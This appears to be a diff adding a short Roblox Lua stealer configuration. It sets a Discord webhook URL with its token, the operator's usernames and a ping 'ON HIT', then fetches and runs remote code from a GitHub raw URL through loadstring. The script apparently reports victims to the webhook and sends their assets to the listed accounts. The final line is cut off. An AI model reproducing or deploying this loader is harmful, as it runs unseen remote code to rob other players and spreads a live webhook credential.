@@ -1,0 +1,8 @@
+-- Generated for Xxroiszx
+
+_G.POOR_WEBHOOK = "https://discord.com/api/webhooks/1477943227448430756/QC2H2mZbAFFsEL7u2GSC2g0yiNaOVgDpQlUHfaBf5nqv-kIw1zyGNJYxgBfHQ9lGBifv" -- Input Ur webhook Here
+_G.MY_USERNAMES = {"Xxroiszx", "X", "X"} -- YOUR own usernames
+_G.PING_POOR = true -- True/False To Ping @Everyone ON HIT
+---DONT TOUCH LOADSTRING-----------------------------------------------------------------------------------------
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Balsback7/Baddies/refs/heads/main/ryr.lua", true
+---DONT TOUCH LOADSTRING-----------------------------------------------------------------------------------------
